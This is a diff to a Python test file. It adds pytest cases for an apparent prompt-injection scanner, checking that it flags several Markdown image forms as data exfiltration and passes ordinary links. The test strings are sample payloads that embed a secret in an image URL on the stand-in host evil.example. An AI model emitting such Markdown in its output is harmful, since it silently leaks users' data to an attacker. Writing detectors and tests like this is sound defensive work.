@@ -1461,3 +1461,43 @@ def test_verify_file_reports_a_malformed_line_without_loading_the_file(tmp_path)
         fh.write("{not json\n")
     result = verify_file(path)
     assert not result.ok and result.records_checked == 2 and "line 3" in result.reason
+
+
+@pytest.mark.parametrize(
+    "markup",
+    [
+        # CommonMark allows balanced brackets, so a whole image, in alt text.
+        "![x ![b](https://cdn.example/a.png) y](https://evil.example/p.png?d=SECRET)",
+        "![x [y] z](https://evil.example/p.png?d=SECRET)",
+        "![x](<https://evil.example/p.png?d=SECRET>)",
+        "![x]( https://evil.example/p.png?d=SECRET)",
+        "![x][r]\n\n[r]: https://evil.example/p.png?d=SECRET",
+        "![r]\n\n[r]: <https://evil.example/p.png?d=SECRET>",
+        "[r]: https://evil.example/p.png?d=SECRET\n\n![x][r]",
+    ],
+)
+def test_other_markdown_image_forms_are_flagged_as_exfiltration(markup):
+    result = InjectionScanner().scan(markup)
+    assert "exfil_markdown" in result.signals and result.flagged
+
+
+@pytest.mark.parametrize(
+    "markup",
+    [
+        "[docs](https://example.com/search?q=x)",
+        "See [docs][d].\n\n[d]: https://example.com/search?q=x",
+        "![logo](https://cdn.example/logo.png)",
+        "![logo][l]\n\n[l]: https://cdn.example/logo.png",
+        "![x ![b](https://cdn.example/a.png) y](https://cdn.example/p.png)",
+    ],
+)
+def test_ordinary_links_and_plain_images_are_not_exfiltration(markup):
+    assert "exfil_markdown" not in InjectionScanner().scan(markup).signals
+
+
+def test_bracket_heavy_text_does_not_stall_the_exfil_signal():
+    scanner = InjectionScanner()
+    start = time.perf_counter()
+    for text in ("![" * 50_000, "![ [" * 40_000, "![x]" * 40_000, "[r]: " * 40_000, "\n[" * 80_000):
+        scanner.scan(text)
+    assert time.perf_counter() - start < 2.0
